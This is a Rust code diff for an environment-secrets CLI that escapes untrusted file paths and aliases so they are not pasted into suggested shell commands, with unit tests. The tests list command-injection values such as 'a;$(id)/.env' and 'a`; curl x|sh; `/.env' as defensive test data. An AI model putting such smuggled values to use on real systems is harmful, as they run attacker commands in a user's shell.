@@ -15,7 +15,7 @@ use std::path::Path;
 use anyhow::{bail, Context, Result};
 use owo_colors::OwoColorize;
 
-use crate::config::{EnvProfile, EnvcrewConfig};
+use crate::config::{escaped_debug, is_display_unsafe, EnvProfile, EnvcrewConfig};
 use crate::crypto;
 use crate::git_index;
 use crate::trust::{self as trust_store, normalize_rel_path, EnvTrustRecord};
@@ -35,10 +35,10 @@ fn ensure_expected_file(
     let expected = expected.map_or_else(|| EnvProfile::for_env(env).file, normalize_rel_path);
     if file != expected {
         bail!(
-            "refusing to {action} `{env}`: `.envcrew.toml` uses `{}`, not the expected `{}` (if that is correct, pass `--file {}`)",
-            file.display(),
-            expected.display(),
-            file.display()
+            "refusing to {action} `{env}`: `.envcrew.toml` uses {}, not the expected {} (if that is correct, pass `--file {}`)",
+            shown_path(&file),
+            shown_path(&expected),
+            path_argument(&file)
         );
     }
     Ok(())
@@ -51,22 +51,48 @@ fn warn_if_tracked(path: &Path, file: &Path, stderr: &mut dyn Write) -> Result<(
     if git_index::is_tracked(path).unwrap_or(false) {
         writeln!(
             stderr,
-            "{} plaintext `{}` is tracked by Git, so its secrets may already be in the history; run `git rm --cached {}`, commit, and rotate them",
+            "{} plaintext {} is tracked by Git, so its secrets may already be in the history; run `git rm --cached {}`, commit, and rotate them",
             "warning:".yellow().bold(),
-            file.display(),
-            file.display()
+            shown_path(file),
+            path_argument(file)
         )?;
     }
     Ok(())
 }
 
+/// Whether `c` is visible and has no special meaning in any shell.
+fn is_plain_char(c: char) -> bool {
+    // Some invisible characters count as letters.
+    (c.is_alphanumeric() && !is_display_unsafe(c)) || matches!(c, '-' | '_' | '.')
+}
+
 /// Whether `alias` can be pasted into any shell as is, and cannot be read as a
 /// fingerprint by `--revoke`.
 fn is_plain_alias(alias: &str) -> bool {
-    !alias.is_empty()
-        && alias
-            .chars()
-            .all(|c| c.is_alphanumeric() || matches!(c, '-' | '_' | '.'))
+    !alias.is_empty() && alias.chars().all(is_plain_char)
+}
+
+/// `path` from `.envcrew.toml` with `/` separators, if it can be pasted into any
+/// shell as is and cannot be read as an option.
+fn plain_path(path: &Path) -> Option<String> {
+    // The config refuses `\` in names, so here it is only the Windows separator.
+    let text = path.to_string_lossy().replace('\\', "/");
+    let is_plain = !text.is_empty()
+        && !text.starts_with('-')
+        && text.chars().all(|c| c == '/' || is_plain_char(c));
+    is_plain.then_some(text)
+}
+
+/// `path` as an argument of a suggested command, with a placeholder when it is
+/// not safe to paste. No quoting style works in every shell.
+fn path_argument(path: &Path) -> String {
+    plain_path(path).unwrap_or_else(|| "<PATH>".to_string())
+}
+
+/// `path` for a message. One that is not plain is quoted and escaped, so that its
+/// text cannot pass for a part of the message.
+fn shown_path(path: &Path) -> String {
+    plain_path(path).map_or_else(|| escaped_debug(path), |text| format!("`{text}`"))
 }
 
 /// `alias` for a message. One that is not plain is quoted and escaped, so that its
@@ -75,7 +101,7 @@ fn shown_alias(alias: &str) -> String {
     if is_plain_alias(alias) {
         format!("`{alias}`")
     } else {
-        format!("the alias {alias:?}")
+        format!("the alias {}", escaped_debug(alias))
     }
 }
 
@@ -145,6 +171,23 @@ impl AliasKeys {
 
     fn all(&self) -> BTreeSet<&String> {
         self.trusted.iter().chain(&self.config).collect()
+    }
+
+    /// The key in `.envcrew.toml`, unless the local trust store binds the alias to
+    /// another one. Then a push may have listed a teammate's key for the alias.
+    fn own_config_key(&self) -> Option<&String> {
+        self.config
+            .as_ref()
+            .filter(|key| self.trusted.is_empty() || self.trusted.contains(*key))
+    }
+
+    /// Whether `record` trusts the alias, also through a `v1` entry, which has no
+    /// alias and is only found by the key in `.envcrew.toml`.
+    fn is_trusted_in(&self, record: &EnvTrustRecord, alias: &str) -> bool {
+        record.recipients.contains_key(alias)
+            || self
+                .own_config_key()
+                .is_some_and(|fingerprint| record.legacy_fingerprints.contains(fingerprint))
     }
 }
 
@@ -287,4 +330,50 @@ fn ensure_local_bindings_unchanged(
         }
     }
     Ok(())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn unusual_paths_are_not_put_into_commands() {
+        for (path, argument, shown) in [
+            (".env", ".env", "`.env`"),
+            (
+                "apps/api-1/.env.prod",
+                "apps/api-1/.env.prod",
+                "`apps/api-1/.env.prod`",
+            ),
+            ("café/.env", "café/.env", "`café/.env`"),
+            ("my app/.env", "<PATH>", "\"my app/.env\""),
+            ("-rf/.env", "<PATH>", "\"-rf/.env\""),
+            ("a;$(id)/.env", "<PATH>", "\"a;$(id)/.env\""),
+            ("a`; run `id/.env", "<PATH>", "\"a`; run `id/.env\""),
+            ("a\u{3164}b/.env", "<PATH>", "\"a\\u{3164}b/.env\""),
+        ] {
+            assert_eq!(path_argument(Path::new(path)), argument);
+            assert_eq!(shown_path(Path::new(path)), shown);
+        }
+    }
+
+    #[test]
+    fn path_errors_do_not_suggest_unsafe_commands() {
+        let check = |file: &str| {
+            ensure_expected_file("lock", "dev", Path::new(file), None)
+                .expect_err(file)
+                .to_string()
+        };
+        assert!(check("app/.env").contains("pass `--file app/.env`"));
+        let err = check("a`; curl x|sh; `/.env");
+        assert!(err.contains("pass `--file <PATH>`"), "{err}");
+        assert_eq!(err.matches("curl").count(), 1, "{err}");
+    }
+
+    #[test]
+    fn invisible_letters_are_not_plain() {
+        assert_eq!(shown_alias("bob"), "`bob`");
+        assert_eq!(shown_alias("bob\u{3164}"), "the alias \"bob\\u{3164}\"");
+        assert!(remove_command("bob\u{3164}", "--all").ends_with("<ALIAS>"));
+    }
 }
